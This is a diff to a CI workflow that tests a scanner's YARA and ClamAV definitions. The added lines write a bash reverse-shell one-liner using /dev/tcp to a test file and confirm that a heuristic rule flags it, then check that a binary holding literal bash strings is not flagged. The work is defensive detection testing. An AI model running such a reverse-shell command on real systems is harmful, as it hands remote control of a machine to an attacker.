@@ -59,7 +59,11 @@ jobs:
           printf 'hello gizlet\n' > "$RUNNER_TEMP/clean.txt"
           test -z "$(yr scan --compiled-rules "$RUNNER_TEMP/defs/high-confidence.yarx" "$RUNNER_TEMP/clean.txt")"
           test -z "$(yr scan --compiled-rules "$RUNNER_TEMP/defs/heuristic.yarx" "$RUNNER_TEMP/clean.txt")"
-          rm -f "$RUNNER_TEMP/eicar.txt" "$RUNNER_TEMP/clean.txt"
+          printf 'bash -i >& /dev/tcp/198.51.100.1/4444 0>&1\n' > "$RUNNER_TEMP/revshell.sh"
+          yr scan --compiled-rules "$RUNNER_TEMP/defs/heuristic.yarx" "$RUNNER_TEMP/revshell.sh" | grep -q Gizlet_Linux_ReverseShell_DevTcp
+          printf '\0/dev/tcp/*/*\0/dev/udp/*/*\0' > "$RUNNER_TEMP/bash-literal.bin"
+          test -z "$(yr scan --compiled-rules "$RUNNER_TEMP/defs/heuristic.yarx" "$RUNNER_TEMP/bash-literal.bin")"
+          rm -f "$RUNNER_TEMP/eicar.txt" "$RUNNER_TEMP/clean.txt" "$RUNNER_TEMP/revshell.sh" "$RUNNER_TEMP/bash-literal.bin"
           cp ~/.cvdupdate/database/main.cvd ~/.cvdupdate/database/daily.cvd ~/.cvdupdate/database/bytecode.cvd "$RUNNER_TEMP/defs/"
           version="$(date -u +%Y%m%dT%H%MZ)-$(sha256sum "$RUNNER_TEMP/defs/daily.cvd" "$RUNNER_TEMP/defs/high-confidence.yarx" "$RUNNER_TEMP/defs/heuristic.yarx" | sha256sum | cut -c1-8)"
           printf '{"defs_version":"%s","clamav":true,"yara":true,"updated_at":"%s"}\n' "$version" "$(date -u +%Y-%m-%dT%H:%M:%SZ)" > "$RUNNER_TEMP/defs/manifest.json"
